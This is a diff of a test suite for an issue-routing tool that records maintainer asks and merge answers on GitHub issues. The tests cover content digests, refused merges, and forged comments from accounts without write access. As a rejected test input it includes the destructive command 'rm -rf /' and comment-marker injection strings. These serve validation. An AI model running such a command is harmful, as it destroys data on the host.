@@ -98,6 +98,12 @@ TITLE, BODY = "Crash on save", "Steps: open, save."
 
 
 def digest(title=TITLE, body=BODY):
+    pair = json.dumps([title, body], ensure_ascii=True, separators=(",", ":"))
+    return hashlib.sha256(pair.encode("ascii")).hexdigest()
+
+
+def short_digest(title=TITLE, body=BODY):
+    """The 16-digit value the first commits of this branch wrote. It is not a digest any more."""
     return hashlib.sha256(f"{title}\n{body}".encode()).hexdigest()[:16]
 
 
@@ -207,7 +213,7 @@ def kind_ask(ask, number=42, issue=EMPTY42, login="octocat", extra=()):
 
 
 def exhausted(head=HEAD, **over):
-    return {"kind": "review-exhausted", "pr": 87, "head": head, "cycles": 3, "findings": 2, **over}
+    return {"kind": "review-exhausted", "pr": 87, "head": head, "cycles": 3, "findings": 2, "failures": 1, **over}
 
 
 rc, out, err = kind_ask(exhausted(pre_existing=1))
@@ -219,6 +225,9 @@ check("A2.2 it blocks the issue and the PR", "**Blocks:** #42 and PR #87" in lin
 check("A2.3 its evidence is the head and the counts, never the findings' text",
       any(l.startswith("**Evidence:** ") and HEAD in l and "3 review cycles" in l and "2 unresolved" in l
           and "1 pre-existing" in l for l in lines), ask)
+check("A2.3b the evidence names how many of them are safety or acceptance-criteria failures, and claims no review on the PR",
+      any(l.startswith("**Evidence:** ") and "2 unresolved findings (1 safety or acceptance-criteria failure)" in l for l in lines)
+      and "the review on the PR" not in ask, ask)
 options = [l for l in lines if re.fullmatch(r"[1-9]\. .+", l)]
 check("A2.4 the recommended first option leaves the PR open; the second merges that one commit",
       len(options) == 2 and "open" in options[0] and options[1].startswith(f"2. Merge PR #87 at commit {HEAD}")
@@ -235,12 +244,17 @@ for action in ("force-push", "delete-branch", "repo-settings", "deploy", "publis
 for label, ask in (
         ("an unknown kind", {"kind": "merge-now"}),
         ("an unknown reserved action", {"kind": "reserved", "action": "rm -rf /"}),
-        ("a missing pr", {"kind": "review-exhausted", "head": HEAD, "cycles": 3, "findings": 2}),
+        ("a missing pr", {"kind": "review-exhausted", "head": HEAD, "cycles": 3, "findings": 2, "failures": 0}),
+        ("no count of safety and acceptance-criteria failures",
+         {"kind": "review-exhausted", "pr": 87, "head": HEAD, "cycles": 3, "findings": 2}),
+        ("a refusal outside the table", exhausted(refused="because")),
+        ("a refusal that is not a string", exhausted(refused=["ci-red"])),
+        ("a refusal with a colon", exhausted(refused="gate:identity")),
         ("a pr that is not a positive integer", exhausted(pr="87")),
         ("a boolean pr", exhausted(pr=True)),
         ("a negative count", exhausted(findings=-1)),
         ("a missing head: a merge answer must name the commit it approves",
-         {"kind": "review-exhausted", "pr": 87, "cycles": 3, "findings": 2}),
+         {"kind": "review-exhausted", "pr": 87, "cycles": 3, "findings": 2, "failures": 0}),
         ("a short head", exhausted(head=HEAD[:12])),
         ("an upper-case head", exhausted(head=HEAD.upper())),
         ("a head that is not a string", exhausted(head=[HEAD])),
@@ -321,6 +335,15 @@ rc, out, err = route_ask(12, issue_file("other-member.json", [
     extra=PERM, injection="yes")
 check("A3.3e another-reason marker by a member without write access leaves no open ask behind",
       rc == 0 and bool(out.get("ask")) and out.get("ask_skip") is None, str(out))
+copied = [comment("octocat", FIRST), comment("mallory", FIRST, assoc="NONE", at="2026-12-02T10:00:00Z")]
+rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(issue_file("copied-ask.json", copied, title=TITLE, body=BODY)).read())
+check("A3.3f a copy of the open ask by an account without write access is no second ask, and it is reported",
+      rc == 0 and [(r["asked_by"], r["asked_at"]) for r in out["asks"]] == [("octocat", "2026-12-01T10:00:00Z")]
+      and [(i["login"], i["what"]) for i in out["ignored"]] == [("mallory", "ask")], str(out))
+twice = [comment("octocat", FIRST), comment("octocat", FIRST, at="2026-12-02T10:00:00Z")]
+rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(issue_file("twice-ask.json", twice, title=TITLE, body=BODY)).read())
+check("A3.3g the run's own second copy is skipped without a report: the first one stays the ask",
+      rc == 0 and [r["asked_at"] for r in out["asks"]] == ["2026-12-01T10:00:00Z"] and out["ignored"] == [], str(out))
 KEPT = "<!-- idd:ask-resolved v1 reason=route-needs-human-injection option=1 by=octocat -->\nkept"
 kept = issue_file("kept.json", [
     comment("octocat", FIRST),
@@ -427,17 +450,96 @@ crit_kept = issue_file("crit-kept.json", [
 rc, out, err = kind_ask(exhausted(), issue=crit_kept)
 check("A3.10c nor after an answer that leaves the PR open", rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
 rc, out, err = kind_ask(exhausted(), issue=crit_done)
-check("A3.10d a merge answer that was recorded and left the PR open is asked again for the same head: "
-      "a gate refused it, and the maintainer decides again",
-      rc == 0 and out.get("ask_skip") is None and (out.get("ask") or "").startswith(f"<!-- idd:ask v1 reason={CRIT_REASON} "), str(out))
-again_crit = issue_file("crit-again.json", [
-    comment("octocat", CRIT), comment("octocat", "/idd answer 2", at="2026-12-02T10:00:00Z"),
-    comment("octocat", NOT_DONE, at="2026-12-03T10:00:00Z"), comment("octocat", CRIT, at="2026-12-04T10:00:00Z")], number=42)
-rc, out, err = kind_ask(exhausted(), issue=again_crit)
-check("A3.10e that second ask is asked once too", rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
-rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(again_crit).read())
-check("A3.10f and it is open: the answer to the first one does not merge on it",
-      [(r["state"], r["effect"]) for r in out["asks"]] == [("open", None)], str(out))
+check("A3.10d a merge answer that was recorded is not asked again as it was: the same commit and the same question",
+      rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
+
+# ── A3.13: a refused merge is asked about once, with its reason ────────────
+TOKENS = ("head-moved", "base-conflict", "changes-differ", "new-findings", "floor-unmet", "gate-dependency", "ci-red",
+          "gate-identity", "merge-failed")
+
+
+def record(reason, result, option=2):
+    rc, out, err = run(["--ask-resolve"], json.dumps({"number": 42, "reason": reason, "option": option, "by": "octocat",
+                                                      "content": D0, "result": result}))
+    return (out or {}).get("comment") or f"NO RECORD rc={rc} {err}"
+
+
+def thread(*bodies, day=1):
+    return [comment("octocat", body, at=f"2026-12-{day + i:02d}T10:00:00Z") for i, body in enumerate(bodies)]
+
+
+FLOOR_REASON = f"{CRIT_REASON}-floor-unmet"
+refused_once = thread(CRIT, "/idd answer 2", record(CRIT_REASON, "floor-unmet"))
+rc, out, err = kind_ask(exhausted(refused="floor-unmet"), issue=issue_file("floor-1.json", refused_once, number=42))
+FLOOR_ASK = (out or {}).get("ask") or ""
+floor_lines = FLOOR_ASK.splitlines()
+check("A3.13 floor unmet: the refused merge is asked about again, in an ask whose reason carries the refusal",
+      rc == 0 and out.get("ask_skip") is None and out.get("ask_reason") == FLOOR_REASON
+      and floor_lines[:1] == [f"<!-- idd:ask v1 reason={FLOOR_REASON} assignee=octocat content={D0} -->"], f"rc={rc} {err} {out}")
+check("A3.13b its evidence says which refusal, for which commit",
+      any(l.startswith("**Evidence:** ") and "`floor-unmet`" in l and HEAD in l and "not carried out" in l
+          and "1 safety or acceptance-criteria failure" in l for l in floor_lines), FLOOR_ASK)
+check("A3.13c and it still asks about that one commit: the second option merges it",
+      any(l.startswith(f"2. Merge PR #87 at commit {HEAD}") for l in floor_lines) and "**Blocks:** #42 and PR #87" in floor_lines, FLOOR_ASK)
+check("A3.13d the record of the refused answer says which refusal too",
+      f"which approved commit {HEAD} only: `floor-unmet`" in refused_once[2]["body"], refused_once[2]["body"])
+floor_open = refused_once + thread(FLOOR_ASK, day=4)
+rc, out, err = kind_ask(exhausted(refused="floor-unmet"), issue=issue_file("floor-2.json", floor_open, number=42))
+check("A3.13e that ask is written once while it is open", rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
+rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(issue_file("floor-2.json", floor_open, number=42)).read())
+check("A3.13f the old answer does not answer the new ask: it is open, for the same PR and commit",
+      rc == 0 and [(r["reason"], r["state"], r["effect"], r["pr"], r["head"]) for r in out["asks"]]
+      == [(CRIT_REASON, "resolved", "merge", 87, HEAD), (FLOOR_REASON, "open", None, 87, HEAD)], str(out))
+floor_loop = floor_open + thread("/idd answer 2", record(FLOOR_REASON, "floor-unmet"), day=5)
+loop_file = issue_file("floor-3.json", floor_loop, number=42)
+rc, out, err = kind_ask(exhausted(refused="floor-unmet"), issue=loop_file)
+check("A3.13g no loop: answered merge again and refused for the same reason on the same commit, nothing is asked a third time",
+      rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before" and out.get("ask_reason") == FLOOR_REASON, str(out))
+rc, out, err = kind_ask(exhausted(), issue=loop_file)
+check("A3.13h nor is the first question asked again for that commit", rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
+rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(loop_file).read())
+check("A3.13i both asks read resolved: no row is open or answered, so no run acts on that commit again",
+      rc == 0 and [(r["state"], r["effect"]) for r in out["asks"]] == [("resolved", "merge")] * 2, str(out))
+rc, out, err = kind_ask(exhausted(refused="ci-red"), issue=loop_file)
+check("A3.13j another refusal of the same commit is another situation: it gets its one ask",
+      rc == 0 and (out.get("ask") or "").startswith(f"<!-- idd:ask v1 reason={CRIT_REASON}-ci-red "), str(out))
+rc, out, err = kind_ask(exhausted(head=HEAD2, refused="floor-unmet"), issue=loop_file)
+check("A3.13k and so is the same refusal of another commit",
+      rc == 0 and (out.get("ask") or "").startswith(f"<!-- idd:ask v1 reason=review-exhausted-pr-87-{HEAD2}-floor-unmet "), str(out))
+for token in TOKENS:
+    rc, out, err = kind_ask({"kind": "review-exhausted", "pr": 87, "head": HEAD, "failures": 0, "refused": token})
+    ask = (out or {}).get("ask") or ""
+    check(f"A3.13l a refusal ({token}) needs no review counts: the ask names it in its reason and its evidence",
+          rc == 0 and ask.startswith(f"<!-- idd:ask v1 reason={CRIT_REASON}-{token} ") and f"(`{token}`)" in ask
+          and "cycles used" not in ask and "unresolved finding" not in ask.split("**Evidence:**")[1], f"rc={rc} {err} {ask}")
+    done = record(CRIT_REASON, token)
+    check(f"A3.13m and a record takes it as its result ({token})",
+          done.startswith(f"<!-- idd:ask-resolved v1 reason={CRIT_REASON} option=2 by=octocat content={D0} -->\n")
+          and f"PR #87 was not merged on this answer, which approved commit {HEAD} only: `{token}`." in done, done)
+longest = f"review-exhausted-pr-4294967295-{HEAD}-gate-dependency"
+rc, out, err = kind_ask({"kind": "review-exhausted", "pr": 4294967295, "head": HEAD, "failures": 0, "refused": "gate-dependency"})
+posted_long = thread((out or {}).get("ask") or "", "/idd answer 2")
+rc2, out2, err2 = run(["--asks", "--login", "octocat", *PERM], open(issue_file("long.json", posted_long, number=42)).read())
+check("A3.13n the longest reason — a ten-digit PR and the longest refusal — is written and read back whole",
+      rc == 0 and out.get("ask_reason") == longest and len(longest) > 80
+      and [(r["reason"], r["effect"], r["pr"]) for r in (out2 or {}).get("asks", [])] == [(longest, "merge", 4294967295)], f"{out} {out2}")
+rc, out, err = run(["--asks", "--login", "octocat", *PERM],
+                   open(issue_file("counted.json", thread(FLOOR_ASK.replace("1 safety", "7 safety")), number=42)).read())
+check("A3.13o a row carries the count of safety and acceptance-criteria failures its ask names: the next review is compared with it",
+      rc == 0 and [r.get("failures") for r in out["asks"]] == [7], str(out))
+rc, out, err = run(["--asks", "--login", "octocat", *PERM],
+                   open(issue_file("counted12.json", thread(FLOOR_ASK.replace("1 safety", "12 safety")), number=42)).read())
+check("A3.13o2 every digit of the count is read", rc == 0 and [r.get("failures") for r in out["asks"]] == [12], str(out))
+rc, out, err = run(["--asks", "--login", "octocat", *PERM],
+                   open(issue_file("uncounted.json", thread(CRIT.replace(" (1 safety or acceptance-criteria failure)", "")), number=42)).read())
+rc2, out2, err2 = run(["--asks", "--login", "octocat", *PERM], open(posted).read())
+check("A3.13p an ask that names none carries null, and so does an ask of another kind",
+      rc == 0 and [r.get("failures", "absent") for r in out["asks"]] == [None]
+      and [r.get("failures", "absent") for r in (out2 or {}).get("asks", [])] == [None], f"{out} {out2}")
+forged = thread(CRIT.replace("1 safety", "0 safety"))
+forged[0]["author"]["login"], forged[0]["authorAssociation"] = "mallory", "NONE"
+rc, out, err = run(["--asks", "--login", "octocat", *PERM], open(issue_file("forged-count.json", forged, number=42)).read())
+check("A3.13q a count in a comment by an account without write access is read by no one", rc == 0 and out["asks"] == [], str(out))
 
 # ── A3b: an ask is for the title and body it was written for ───────────────
 def asks_of(path, extra=PERM, login="octocat"):
@@ -464,6 +566,63 @@ rc, out, err = asks_of(text_issue("no-digest.json", no_digest))
 check("A3.11d an ask that names no text is tied to none: a release answer to it never counts",
       FIRST != no_digest[0]["body"] and out["asks"][0].get("state") == "open" and out["asks"][0].get("edited") is True
       and out["asks"][0].get("content") is None, str(out))
+S0 = short_digest()
+short_ask = [comment("octocat", FIRST.replace(f" content={D0}", f" content={S0}")), ANSWERED[1]]
+rc, out, err = asks_of(text_issue("short-digest.json", short_ask))
+row = (out.get("asks") or [{}])[0]
+check("A3.11d3 an ask that carries a 16-digit digest is read, but its digest matches nothing: the release answer never counts",
+      len(S0) == 16 and f"content={S0} -->" in short_ask[0]["body"] and row.get("state") == "open" and row.get("edited") is True
+      and row.get("content") is None and [i["why"] for i in out["ignored"]] == ["edited"], str(out))
+rc, out, err = kind_ask({"kind": "again", "reason": "route-needs-human-injection"}, number=12,
+                        issue=text_issue("short-digest.json", short_ask), extra=PERM)
+check("A3.11d4 so it is asked again, with the full digest",
+      rc == 0 and (out.get("ask") or "").splitlines()[:1]
+      == [f"<!-- idd:ask v1 reason=route-needs-human-injection assignee=octocat content={D0} -->"], str(out))
+short_kept = [short_ask[0], comment("hubot-maintainer", "/idd answer 1", assoc="COLLABORATOR", at="2026-12-02T10:00:00Z")]
+rc, out, err = asks_of(text_issue("short-kept.json", short_kept))
+row = dict((out.get("asks") or [{}])[0])
+rc2, rec, err = run(["--ask-resolve"], json.dumps(row))
+check("A3.11d4b a keep answer to such an ask still counts and is recorded, naming no text",
+      (row.get("state"), row.get("effect"), row.get("content")) == ("answered", "keep", None) and out["ignored"] == []
+      and rc2 == 0 and (rec.get("comment") or "").splitlines()[:1]
+      == ["<!-- idd:ask-resolved v1 reason=route-needs-human-injection option=1 by=hubot-maintainer -->"], f"{out} {rec} {err}")
+short_record = ANSWERED + [comment("octocat", RELEASE_RECORD.replace(f" content={D0}", f" content={S0}"), at="2026-12-03T10:00:00Z")]
+rc, out, err = route_ask(12, text_issue("short-record.json", short_record), extra=PERM, injection="yes")
+check("A3.11d5 a release recorded with a 16-digit digest holds for no text: the reason is asked again",
+      f"content={S0} -->" in short_record[2]["body"] and rc == 0 and out.get("ask_skip") is None
+      and f"content={D0} -->" in (out.get("ask") or ""), str(out))
+for label, value in (("a 16-digit prefix", D0[:16]), ("63 digits", D0[:63]), ("65 digits", D0 + "0"), ("upper case", D0.upper())):
+    cut_ask = [comment("octocat", FIRST.replace(f" content={D0}", f" content={value}")), ANSWERED[1]]
+    rc, out, err = asks_of(text_issue("cut-digest.json", cut_ask))
+    check(f"A3.11d6 {label} of the right digest is not the digest: no release on it",
+          rc == 0 and all(r.get("state") == "open" and r.get("content") is None for r in out["asks"]), str(out))
+    check(f"A3.11d6b {label}: lower-case hex of another length is still an ask that holds; anything else is no marker",
+          rc == 0 and len(out["asks"]) == (1 if value == value.lower() else 0), str(out))
+# Title and body are framed: moving a line across the boundary changes the digest.
+moved = [comment("octocat", FIRST.replace(f" content={D0}", f" content={digest('t', 'x' + chr(10) + 'y')}")), ANSWERED[1]]
+rc, out, err = asks_of(text_issue("frame-a.json", moved, title="t", body="x\ny"))
+rc2, out2, err2 = asks_of(text_issue("frame-b.json", moved, title="t\nx", body="y"))
+check("A3.11d7 the title and the body are framed: a line moved from the body into the title is another text",
+      digest("t", "x\ny") != digest("t\nx", "y")
+      and out["asks"][0].get("state") == "answered" and out["asks"][0].get("edited") is False
+      and out2["asks"][0].get("state") == "open" and out2["asks"][0].get("edited") is True, f"{out} {out2}")
+for label, (ta, ba), (tb, bb) in (
+        ("a quote and a comma", ('a","b', "c"), ("a", 'b","c')),
+        ("a closing bracket", ('a"]', "b"), ("a", ']"b')),
+        ("an empty body", ("ab", ""), ("a", "b")),
+        ("a backslash", ("a\\", "b"), ("a", "\\b"))):
+    rc, out, err = route_ask(12, issue_file("frame.json", [], title=ta, body=ba), injection="yes")
+    rc2, out2, err2 = route_ask(12, issue_file("frame.json", [], title=tb, body=bb), injection="yes")
+    one, two = out["ask"].splitlines()[0], out2["ask"].splitlines()[0]
+    check(f"A3.11d8 no title/body pair shares a digest with a shifted one — {label}",
+          one.endswith(f" content={digest(ta, ba)} -->") and two.endswith(f" content={digest(tb, bb)} -->") and one != two, f"{one} {two}")
+rc, out, err = route_ask(12, issue_file("unicode.json", [], title="Crash — naïve café ☕", body="日本語 \ud83d\ude00"), injection="yes")
+check("A3.11d9 the digest is the SHA-256 of the ASCII-escaped JSON pair with no spaces: non-ASCII text has one digest on every host",
+      out["ask"].splitlines()[0].endswith(" content=" + hashlib.sha256(
+          '["Crash \\u2014 na\\u00efve caf\\u00e9 \\u2615","\\u65e5\\u672c\\u8a9e \\ud83d\\ude00"]'.encode("ascii")).hexdigest() + " -->"),
+      out["ask"].splitlines()[0])
+check("A3.11d10 a digest is 64 lower-case hex digits",
+      re.fullmatch(r"[0-9a-f]{64}", D0) is not None and FIRST.splitlines()[0].endswith(f" content={D0} -->"), FIRST.splitlines()[0])
 rc, out, err = asks_of(issue_file("no-digest-no-text.json", no_digest, title=None, body=None))
 check("A3.11d2 nor when the read carries no title and body either: two missing digests are not a match",
       out["asks"][0].get("state") == "open" and out["asks"][0].get("edited") is True
@@ -502,6 +661,12 @@ rc, out, err = asks_of(text_issue("reasked.json", reasked, body=INJECTED))
 check("A3.12c posted, the new ask is the ask: open, for the current text, and the answer to the old one does not answer it",
       [(r["state"], r["option"], r["edited"], r["content"], r["asked_at"]) for r in out["asks"]]
       == [("open", None, False, digest(body=INJECTED), "2026-12-03T10:00:00Z")] and out["ignored"] == [], str(out))
+noise = comment("mallory", "/idd answer 2", assoc="NONE", at="2026-12-01T12:00:00Z")
+rc, before, err = asks_of(text_issue("noise.json", [ANSWERED[0], noise]))
+rc, out, err = asks_of(text_issue("noise-reasked.json", [ANSWERED[0], noise, reasked[-1]], body=INJECTED))
+check("A3.12c2 what was ignored under the old ask is not reported under the new one",
+      [(i["login"], i["what"]) for i in before["ignored"]] == [("mallory", "answer")]
+      and [r["asked_at"] for r in out["asks"]] == ["2026-12-03T10:00:00Z"] and out["ignored"] == [], f"{before} {out}")
 rc, out, err = kind_ask(AGAIN, number=12, issue=text_issue("reasked.json", reasked, body=INJECTED), extra=PERM)
 check("A3.12d the text is asked about once: a second `again` renders nothing",
       rc == 0 and out.get("ask") is None and out.get("ask_skip") == "asked-before", str(out))
@@ -816,7 +981,7 @@ asked = {}
 for key, over in (("t-b", {"title": "T", "body": "B"}), ("t-b2", {"title": "T", "body": "B2"}), ("t2-b", {"title": "T2", "body": "B"}),
                   ("no-body", {"title": "T", "body": None}), ("no-title", {"title": None, "body": "B"})):
     rc, out, err = route_ask(12, issue_file("digest.json", [], **over), injection="yes")
-    m = re.fullmatch(r"<!-- idd:ask v1 reason=\S+ assignee=octocat(?: content=([0-9a-f]{16}))? -->", out["ask"].splitlines()[0])
+    m = re.fullmatch(r"<!-- idd:ask v1 reason=\S+ assignee=octocat(?: content=([0-9a-f]{64}))? -->", out["ask"].splitlines()[0])
     asked[key] = m.group(1) if m else "no marker"
 check("A4.21b the digest in an ask covers the title and the body: it changes with either, and is left out when either is missing",
       asked["t-b"] == digest("T", "B") and len({asked["t-b"], asked["t-b2"], asked["t2-b"]}) == 3
@@ -914,9 +1079,14 @@ rc, out2, err = state([ASK, COLLAB, comment("octocat", rec, at="2026-12-03T10:00
 check("A6.3 posted, the record reads back as resolved", only(out2).get("state") == "resolved", str(out2))
 rc, out, err = resolve({"number": 12, "reason": "route-needs-human-injection", "option": 1, "by": "octocat"})
 check("A6.4 a keep answer's record says the label stays", rc == 0 and "kept" in out["comment"], str(out))
-rc, out, err = resolve({"number": 42, "reason": CRIT_REASON, "option": 2, "by": "octocat", "result": "not-done"})
-check("A6.5 a merge that did not happen is recorded as not merged on this answer, with the commit it approved",
-      rc == 0 and "PR #87 was not merged on this answer" in out["comment"] and HEAD in out["comment"], str(out))
+rc, out, err = resolve({"number": 42, "reason": CRIT_REASON, "option": 2, "by": "octocat", "result": "base-conflict"})
+check("A6.5 a merge that did not happen is recorded as not merged on this answer, with the commit it approved and the refusal",
+      rc == 0 and "PR #87 was not merged on this answer" in out["comment"] and HEAD in out["comment"]
+      and "`base-conflict`" in out["comment"], str(out))
+rc, out, err = resolve({"number": 42, "reason": FLOOR_REASON, "option": 2, "by": "octocat", "result": "floor-unmet"})
+check("A6.5b the answer to an ask that carries a refusal is recorded under that ask's reason, for the same commit",
+      rc == 0 and out["comment"].startswith(f"<!-- idd:ask-resolved v1 reason={FLOOR_REASON} option=2 by=octocat -->\n")
+      and f"approved commit {HEAD} only: `floor-unmet`." in out["comment"], str(out))
 rc, out, err = resolve({"number": 42, "reason": CRIT_REASON, "option": 2, "by": "octocat"})
 check("A6.6 a merge that went through is recorded as merged at the approved head",
       rc == 0 and f"was merged at commit {HEAD}" in out["comment"], str(out))
@@ -931,7 +1101,11 @@ for label, payload in (
         ("no answerer", {"number": 12, "reason": "route-needs-human-injection", "option": 1}),
         ("an answerer outside the login grammar", {"number": 12, "reason": "route-needs-human-injection", "option": 1, "by": "a b --> x"}),
         ("a content that is not a digest", {"number": 12, "reason": "route-needs-human-injection", "option": 2, "by": "octocat", "content": "x --> y"}),
-        ("not-done on an answer that merges nothing", {"number": 12, "reason": "route-needs-human-injection", "option": 2, "by": "octocat", "result": "not-done"}),
+        ("a refusal on an answer that merges nothing", {"number": 12, "reason": "route-needs-human-injection", "option": 2, "by": "octocat", "result": "ci-red"}),
+        ("a refusal on the option that leaves the PR open", {"number": 42, "reason": CRIT_REASON, "option": 1, "by": "octocat", "result": "ci-red"}),
+        ("a merge that did not happen, with no refusal named", {"number": 42, "reason": CRIT_REASON, "option": 2, "by": "octocat", "result": "not-done"}),
+        ("a 16-digit content", {"number": 12, "reason": "route-needs-human-injection", "option": 2, "by": "octocat", "content": D0[:16]}),
+        ("a merge reason with a refusal outside the table", {"number": 42, "reason": CRIT_REASON + "-because", "option": 2, "by": "octocat"}),
         ("an unknown result", {"number": 12, "reason": "route-needs-human-injection", "option": 2, "by": "octocat", "result": "maybe"})):
     rc, out, err = resolve(payload)
     check(f"A6.8 a record for {label} is exit 3", rc == 3 and err.startswith("✗ gi-route:"), f"rc={rc} {err}")
@@ -946,7 +1120,7 @@ while IFS= read -r line; do
   esac
 done < "$TMP/behaviour.txt"
 n="$(grep -c '^ok \|^FAIL ' "$TMP/behaviour.txt" || true)"
-[ "$(tail -n 1 "$TMP/behaviour.txt")" = "END" ] && [ "$n" -ge 245 ] && pass "A0 the behavioural half ran to its end ($n checks)" \
+[ "$(tail -n 1 "$TMP/behaviour.txt")" = "END" ] && [ "$n" -ge 300 ] && pass "A0 the behavioural half ran to its end ($n checks)" \
   || fail "A0 the behavioural half stopped early ($n checks) — $(tail -3 "$TMP/behaviour.txt" | tr '\n' ' ')"
 
 python3 "$ROUTE" --help | grep -- '--ask-resolve' >/dev/null && pass "A6.9 --help lists the ask modes" || fail "A6.9 --help lacks --ask-resolve"
@@ -1000,21 +1174,48 @@ if [ -f "$ASKS" ]; then
     pass "A7.16c5 no line that reads asks deletes its input"
   fi
   hasflat "$ASKS" '**Asks need this account'"'"'s write access.**' "A7.16c6 an account without write access writes and reads no ask"
-  hasflat "$ASKS" '"head": "{head}", "cycles": {review_cycles}, "findings": {remaining issue count}, "pre_existing": {pre-existing count}}` — `{head}` is what `gh pr view {pr_number} --json headRefOid --jq .headRefOid` prints after the review' \
-    "A7.16c7 the critical ask names the PR head it asks about"
+  hasflat "$ASKS" '"head": "{head}", "cycles": {review_cycles}, "findings": {remaining issue count}, "failures": {those that are safety or acceptance-criteria failures}, "pre_existing": {pre-existing count}}` — `{head}` is what `gh pr view {pr_number} --json headRefOid --jq .headRefOid` prints after the review' \
+    "A7.16c7 the critical ask names the PR head it asks about, and its safety and acceptance-criteria failures"
+  hasflat "$ASKS" '| a `merge` answer was refused | `{"kind": "review-exhausted", "pr": {pr}, "head": "{head}", "failures": {the last review'"'"'s count, else the row'"'"'s}, "refused": "{refusal}"}` |' \
+    "A7.16c7b a refused merge answer has its own ask object, with the refusal"
   hasflat "$ASKS" 'the issue'"'"'s author included when they have it' "A7.16c8 the issue's author answers with write access, and only then"
   [ "$(grep -c -- '--json number,title,body,labels,comments' "$ASKS")" -eq 3 ] \
     && pass "A7.16c9 every read of an issue for asks carries its title and body" || fail "A7.16c9 a read for asks lacks title,body"
-  hasflat "$PHASE34" 'Step 2b merges only when its `{verified_head}` is `head`' "A7.16c10 a merge answer merges only the commit it approved"
-  hasflat "$PHASE34" '**A gate or the merge refused, or any other `{verified_head}`**: never merge, never fix. Record the answer as `not-done` first, then run the critical step above, which asks again.' \
-    "A7.16c11 a refused gate or a moved head is never merged and never fixed on the answer: a new ask follows"
-  hasflat "$PHASE34" 'does not print `head`: record the answer as `not-done` first, then run this iteration as any other from *Step 3.1*' \
-    "A7.16c12 the head is checked before the review, too"
+  hasflat "$PHASE34" 'Step 2b'"'"'s shell merges `{approved_head}` only; then record the answer.' "A7.16c10 a merge answer merges only the commit it approved"
+  has "$PHASE34" '[ "$verified_head" = "{approved_head}" ] || verified_head=""' "A7.16c10b the merge shell itself compares the verified head with the approved one"
+  hasflat "$PHASE34" '`{approved_head}` is `{verified_head}`, or for an answered `merge` (below) the commit its entry check printed' \
+    "A7.16c10c the approved head is bound for every Step 2b merge"
+  hasflat "$PHASE34" 'never merge, never fix. Record the answer with it as `result` first, then run the critical step above with `"refused": "{refusal}"` and the PR'"'"'s live head in its ask object.' \
+    "A7.16c11 a refusal is never merged and never fixed on the answer: it is recorded with its reason, and one ask follows"
+  hasflat "$PHASE34" '`ask_skip` `asked-before` there: this refusal of that commit was asked about before, and nothing is asked twice.' \
+    "A7.16c11b the same refusal of the same commit is not asked about again"
+  for token in $(python3 - "$ROUTE" <<'PY'
+import importlib.util, sys
+spec = importlib.util.spec_from_file_location("gi_route", sys.argv[1])
+mod = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(mod)
+print(" ".join(mod.REFUSED))
+PY
+  ); do
+    flat "$PHASE34" | grep -F -- '**An iteration that *Collect answers* started for a `merge` answer**' >/dev/null \
+      && sed -n '/^\*\*An iteration that \*Collect answers\* started/,/^---$/p' "$PHASE34" | grep -F -- "\`$token\`" >/dev/null \
+      && pass "A7.16c11c the phase file names the refusal $token" || fail "A7.16c11c the phase file does not name the refusal $token"
+  done
+  hasflat "$PHASE34" '**`head-moved`**: record the answer with that `result` first, then run this iteration as any other from *Step 3.1*, fixer included.' \
+    "A7.16c12 the head is checked before the review, too: a moved head is recorded, then an iteration like any other"
+  hasflat "$PHASE34" 'No output or a non-zero exit: stop the iteration and leave the answer unrecorded, so the next run repeats it.' \
+    "A7.16c12b an entry check that could not read the PR spends no answer"
+  has "$PHASE34" '  gh pr update-branch {pr_number} >&2 || { echo base-conflict; exit; }' "A7.16c12c the branch is updated by a base merge, and a failed update is base-conflict"
+  hasnt "$PHASE34" 'update-branch {pr_number} --rebase' "A7.16c12d never by a rebase"
+  has "$PHASE34" '  [ "$new" != "$head" ] && [ "$(pid "$new")" = "$was" ] && echo "ok $new" || echo changes-differ' \
+    "A7.16c12e the updated head is accepted only when the PR's patch-id is the approved one"
   # A merge answer is carried out by a review that cannot move the head.
   hasflat "$PHASE34" 'spawn *Step 3.1*'"'"'s reviewer with `{review_only}` `yes`: one pass that fixes and pushes nothing' \
     "A7.16c13 the answered merge is reviewed once, with no fix and no push"
-  hasflat "$PHASE34" 'Whatever it returns, unresolved findings write no ask: the answer is the decision.' \
-    "A7.16c14 the findings the maintainer approved do not stop the merge: the gates decide"
+  hasflat "$PHASE34" 'More safety or acceptance-criteria failures than the row'"'"'s `failures` (`null` is 0) is the refusal `new-findings`; any other unresolved finding writes no ask: the answer is the decision.' \
+    "A7.16c14 the findings the maintainer approved do not stop the merge; a new safety or acceptance-criteria failure does"
+  hasflat "$PHASE34" 'Follow the non-critical flow above — Step 1'"'"'s follow-up issue when findings remain, the four Step 2a gates (Step 5.1c included), Step 2b'"'"'s guarded merge' \
+    "A7.16c14b the answered merge files the follow-up issue and passes all four Step 2a gates, the identity gate included"
   hasflat "$PHASE34" '`{review_cycles}`, `{review_only}`, `{resume}`' "A7.16c15 Step 3.1 binds review_only"
   REVIEWER="$AP/references/prompts/reviewer.md"
   hasflat "$REVIEWER" 'review_only: {review_only} — on yes, also pass --review-only: one pass, and never fix, commit or push, whatever the lines above say.' \
@@ -1023,8 +1224,8 @@ if [ -f "$ASKS" ]; then
     "A7.16c17 review_only is yes for an answered merge only"
   grep -F '| PR reviewer (Phases 3-4) |' "$AP/references/spawning.md" | grep -F '`review_only`' >/dev/null \
     && pass "A7.16c18 the reviewer spawn lists review_only" || fail "A7.16c18 the reviewer spawn does not list review_only"
-  grep -E '^\| `merge` \|' "$ASKS" | grep -F 'no pick, no resolver, no fix' >/dev/null \
-    && pass "A7.16c19 the merge answer's iteration has no fix step" || fail "A7.16c19 the merge row allows a fix"
+  grep -E '^\| `merge` \|' "$ASKS" | grep -F 'no pick, no resolver, and no fix unless the head has moved' >/dev/null \
